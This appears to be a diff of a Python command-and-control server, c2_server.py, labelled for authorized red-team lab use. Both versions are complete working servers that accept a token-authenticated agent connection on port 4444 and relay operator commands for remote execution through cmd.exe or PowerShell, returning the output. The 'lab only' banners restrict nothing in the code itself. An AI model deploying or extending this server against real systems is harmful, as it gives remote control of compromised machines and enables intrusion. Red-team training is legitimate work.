@@ -1,159 +1,240 @@
-# c2_server.py
-# Lightweight C2 server for authorized Red Team lab use only.
-# Python 3.8+ | socket | stdlib only
+#!/usr/bin/env python3
+"""
+c2_server.py — Lightweight authorized Red Team lab C2 server
+Strictly for authorized lab testing only.
+CMD / PowerShell remote execution only. No persistence, no evasion, no exfil.
+"""
 
 import socket
 import threading
-import hashlib
-import time
-import os
-from datetime import datetime
+import logging
+import argparse
+import sys
+from datetime import datetime, timezone
 
-# ============== CONFIG ==============
-HOST = "0.0.0.0"          # listen address
-PORT = 4444               # listen port
-SECRET = "lab-secret-change-me"   # shared secret (change this)
+# ---------------------------------------------------------------------------
+# Config defaults (override via CLI)
+# ---------------------------------------------------------------------------
+DEFAULT_HOST = "0.0.0.0"
+DEFAULT_PORT = 4444
+DEFAULT_TOKEN = "lab-secret-change-me"
+RECV_BUFFER = 65536
 LOG_FILE = "c2_audit.log"
-BUFFER = 4096
-# ====================================
 
-def log(msg: str):
-    ts = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
-    line = f"[{ts}] {msg}"
-    print(line)
-    with open(LOG_FILE, "a", encoding="utf-8") as f:
-        f.write(line + "\n")
+# ---------------------------------------------------------------------------
+# Audit logger
+# ---------------------------------------------------------------------------
+logging.basicConfig(
+    level=logging.INFO,
+    format="%(asctime)s | %(levelname)s | %(message)s",
+    datefmt="%Y-%m-%d %H:%M:%S",
+    handlers=[
+        logging.FileHandler(LOG_FILE, encoding="utf-8"),
+        logging.StreamHandler(sys.stdout),
+    ],
+)
+log = logging.getLogger("c2_server")
 
-def token_hash(secret: str) -> str:
-    return hashlib.sha256(secret.encode()).hexdigest()
 
 class C2Server:
-    def __init__(self, host: str, port: int, secret: str):
+    def __init__(self, host: str, port: int, token: str):
         self.host = host
         self.port = port
-        self.secret_hash = token_hash(secret)
+        self.token = token
         self.sock = None
         self.client = None
-        self.addr = None
+        self.client_addr = None
         self.lock = threading.Lock()
-        self.running = True
+        self.running = False
 
     def start(self):
         self.sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
         self.sock.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
         self.sock.bind((self.host, self.port))
         self.sock.listen(1)
-        log(f"C2 listening on {self.host}:{self.port}")
-        log("Waiting for agent...")
+        self.running = True
+        log.info(f"C2 server listening on {self.host}:{self.port}")
+        log.info("Waiting for agent connection (token required)...")
+
+        accept_thread = threading.Thread(target=self._accept_loop, daemon=True)
+        accept_thread.start()
+
+        self._operator_loop()
+
+    def _accept_loop(self):
+        while self.running:
+            try:
+                conn, addr = self.sock.accept()
+                log.info(f"Incoming connection from {addr}")
+                # Token handshake
+                conn.settimeout(10.0)
+                try:
+                    data = conn.recv(RECV_BUFFER)
+                    if not data:
+                        conn.close()
+                        continue
+                    msg = data.decode("utf-8", errors="replace").strip()
+                    if not msg.startswith("AUTH "):
+                        log.warning(f"Rejected {addr}: missing AUTH prefix")
+                        conn.sendall(b"AUTH_FAIL\n")
+                        conn.close()
+                        continue
+                    presented = msg[5:].strip()
+                    if presented != self.token:
+                        log.warning(f"Rejected {addr}: invalid token")
+                        conn.sendall(b"AUTH_FAIL\n")
+                        conn.close()
+                        continue
+                    conn.sendall(b"AUTH_OK\n")
+                    conn.settimeout(None)
+                    with self.lock:
+                        if self.client is not None:
+                            try:
+                                self.client.close()
+                            except Exception:
+                                pass
+                        self.client = conn
+                        self.client_addr = addr
+                    log.info(f"Agent authenticated from {addr}")
+                except socket.timeout:
+                    log.warning(f"Auth timeout from {addr}")
+                    conn.close()
+                except Exception as e:
+                    log.error(f"Auth error from {addr}: {e}")
+                    try:
+                        conn.close()
+                    except Exception:
+                        pass
+            except OSError:
+                if self.running:
+                    log.error("Accept loop error")
+                break
+
+    def _operator_loop(self):
+        print("\n=== C2 Operator Console ===")
+        print("Commands:")
+        print("  cmd <command>   → run via cmd.exe /c")
+        print("  ps  <command>   → run via powershell.exe -Command")
+        print("  help            → show this help")
+        print("  exit / quit     → shut down server")
+        print("===========================\n")
 
         while self.running:
             try:
-                self.client, self.addr = self.sock.accept()
-                log(f"Connection from {self.addr[0]}:{self.addr[1]}")
-                if not self._handshake():
-                    log("Handshake failed — closing")
-                    self.client.close()
-                    self.client = None
-                    continue
-                log("Agent authenticated")
-                self._command_loop()
-            except Exception as e:
-                log(f"Accept/loop error: {e}")
-                time.sleep(1)
+                line = input("c2> ").strip()
+            except (EOFError, KeyboardInterrupt):
+                print()
+                break
 
-    def _handshake(self) -> bool:
-        try:
-            self.client.settimeout(10)
-            data = self.client.recv(BUFFER).decode(errors="ignore").strip()
-            if data == self.secret_hash:
-                self.client.sendall(b"OK\n")
-                self.client.settimeout(None)
-                return True
-            self.client.sendall(b"FAIL\n")
-            return False
-        except Exception as e:
-            log(f"Handshake error: {e}")
-            return False
+            if not line:
+                continue
 
-    def _command_loop(self):
-        while self.running and self.client:
+            low = line.lower()
+            if low in ("exit", "quit"):
+                break
+            if low == "help":
+                print("  cmd <command>   → run via cmd.exe /c")
+                print("  ps  <command>   → run via powershell.exe -Command")
+                print("  exit / quit     → shut down server")
+                continue
+
+            if not (line.startswith("cmd ") or line.startswith("ps ")):
+                print("[!] Prefix required: 'cmd <command>' or 'ps <command>'")
+                continue
+
+            with self.lock:
+                client = self.client
+                addr = self.client_addr
+
+            if client is None:
+                print("[!] No agent connected. Waiting...")
+                continue
+
             try:
-                cmd = input("c2> ").strip()
-                if not cmd:
-                    continue
-                if cmd.lower() in ("exit", "quit"):
-                    log("Operator exit")
-                    self.client.sendall(b"EXIT\n")
-                    break
-                if not (cmd.startswith("cmd ") or cmd.startswith("ps ")):
-                    print("Use: cmd <command>  |  ps <command>")
+                payload = (line + "\n").encode("utf-8")
+                client.sendall(payload)
+                log.info(f"SENT to {addr}: {line}")
+
+                # Receive response (length-prefixed)
+                header = b""
+                while b"\n" not in header:
+                    chunk = client.recv(1)
+                    if not chunk:
+                        raise ConnectionError("Agent disconnected during header")
+                    header += chunk
+                length_str = header.decode("utf-8", errors="replace").strip()
+                try:
+                    length = int(length_str)
+                except ValueError:
+                    print(f"[!] Bad length header from agent: {length_str!r}")
                     continue
 
-                with self.lock:
-                    self.client.sendall((cmd + "\n").encode())
-                    # receive until end marker
-                    chunks = []
-                    while True:
-                        data = self.client.recv(BUFFER)
-                        if not data:
-                            raise ConnectionError("Agent disconnected")
-                        text = data.decode(errors="replace")
-                        if "<<<END>>>" in text:
-                            text = text.replace("<<<END>>>", "")
-                            chunks.append(text)
-                            break
-                        chunks.append(text)
-                    output = "".join(chunks)
-                    print(output, end="" if output.endswith("\n") else "\n")
-                    log(f"CMD [{self.addr[0]}]: {cmd}")
-                    if output.strip():
-                        log(f"OUT: {output[:200].replace(chr(10), ' ')}...")
+                data = b""
+                while len(data) < length:
+                    chunk = client.recv(min(RECV_BUFFER, length - len(data)))
+                    if not chunk:
+                        raise ConnectionError("Agent disconnected during body")
+                    data += chunk
+
+                output = data.decode("utf-8", errors="replace")
+                print("--- agent output ---")
+                print(output, end="" if output.endswith("\n") else "\n")
+                print("--- end ---")
+                log.info(f"RECV from {addr}: {len(data)} bytes")
             except (ConnectionError, BrokenPipeError, OSError) as e:
-                log(f"Agent dropped: {e}")
-                break
-            except KeyboardInterrupt:
-                log("Keyboard interrupt — shutting down")
-                self.running = False
-                break
+                print(f"[!] Agent connection lost: {e}")
+                log.warning(f"Agent lost ({addr}): {e}")
+                with self.lock:
+                    try:
+                        if self.client:
+                            self.client.close()
+                    except Exception:
+                        pass
+                    self.client = None
+                    self.client_addr = None
             except Exception as e:
-                log(f"Command error: {e}")
-                break
+                print(f"[!] Error: {e}")
+                log.error(f"Operator loop error: {e}")
 
-        if self.client:
-            try:
-                self.client.close()
-            except Exception:
-                pass
-            self.client = None
-            log("Agent session closed — waiting for reconnect...")
+        self.shutdown()
 
-    def stop(self):
+    def shutdown(self):
         self.running = False
-        if self.client:
-            try:
-                self.client.close()
-            except Exception:
-                pass
+        with self.lock:
+            if self.client:
+                try:
+                    self.client.close()
+                except Exception:
+                    pass
+                self.client = None
         if self.sock:
             try:
                 self.sock.close()
             except Exception:
                 pass
+        log.info("Server shut down")
+
+
+def main():
+    parser = argparse.ArgumentParser(
+        description="Lightweight authorized lab C2 server (CMD / PowerShell only)"
+    )
+    parser.add_argument("--host", default=DEFAULT_HOST, help=f"Bind address (default: {DEFAULT_HOST})")
+    parser.add_argument("--port", type=int, default=DEFAULT_PORT, help=f"Port (default: {DEFAULT_PORT})")
+    parser.add_argument("--token", default=DEFAULT_TOKEN, help="Shared secret token")
+    args = parser.parse_args()
+
+    print("=" * 60)
+    print("  AUTHORIZED LAB USE ONLY")
+    print("  No persistence • No privilege escalation • No evasion • No exfil")
+    print("=" * 60)
+
+    server = C2Server(args.host, args.port, args.token)
+    try:
+        server.start()
+    except KeyboardInterrupt:
+        server.shutdown()
+
 
 if __name__ == "__main__":
-    print("=" * 50)
-    print("  Lightweight C2 Server — LAB USE ONLY")
-    print("  Authorized Red Team testing environment")
-    print("=" * 50)
-    print(f"Shared secret: {SECRET}")
-    print("Commands: cmd <cmd>  |  ps <powershell>")
-    print("Type exit to quit\n")
-
-    srv = C2Server(HOST, PORT, SECRET)
-    try:
-        srv.start()
-    except KeyboardInterrupt:
-        print("\nShutting down...")
-    finally:
-        srv.stop()
-        log("Server stopped")
+    main()
